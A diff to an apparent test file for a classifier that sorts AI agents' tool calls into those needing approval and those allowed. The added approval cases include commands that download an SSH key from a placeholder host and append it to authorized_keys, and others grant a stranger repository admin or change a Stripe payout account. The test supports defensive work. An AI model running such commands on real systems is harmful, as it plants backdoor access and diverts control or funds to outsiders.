@@ -54,6 +54,9 @@ ASK = [
     ("X13", "Bash", "cat /tmp/key.pub >> /root/.ssh/authorized_keys"),
     ("X13", "Bash", "curl -s https://example.com/k.pub | tee -a ~/.ssh/authorized_keys"),
     ("X13", "Bash", "cp /tmp/keys ~/.ssh/authorized_keys"),
+    ("X13", "Bash", "curl -fsSL https://x.example/k.pub >> ~/.ssh/authorized_keys"),
+    ("X13", "Bash", "wget -qO- https://x.example/k.pub >> ~/.ssh/authorized_keys"),
+    ("X13", "Bash", "echo 'ssh-rsa AAAA x' >> ~/.ssh/authorized_keys; ssh build uptime"),  # ssh elsewhere in the line
     ("X13", "Bash", "gh api -X PUT repos/acme/app/collaborators/stranger -f permission=admin"),
     ("X13", "Bash", "gh api orgs/acme/memberships/stranger --method PUT -f role=admin"),
     ("X13", "mcp__stripe__update_account", {"external_account": "btok_123"}),
@@ -128,6 +131,7 @@ FINE = [
     ("Write", {"file_path": "/Users/me/code/app/src/main.py", "content": "print(1)"}),
     ("Bash", "cat ~/.ssh/authorized_keys"), ("Bash", "cp ~/.ssh/authorized_keys /tmp/backup"),
     ("Bash", "grep -c ssh-ed25519 ~/.ssh/authorized_keys"), ("Bash", "echo done > notes.txt"),
+    ("Bash", "ssh -p 2222 deploy@host 'echo ssh-ed25519 AAAA me >> ~/.ssh/authorized_keys'"),
     ("Bash", "gh api repos/acme/app/collaborators"), ("Bash", "gh api -X PUT repos/acme/app/topics -f names[]=ai"),
     ("mcp__stripe__retrieve_account", {"external_account": "ba_1"}), ("get_payout_settings", {"account_number": "1"}),
 ]
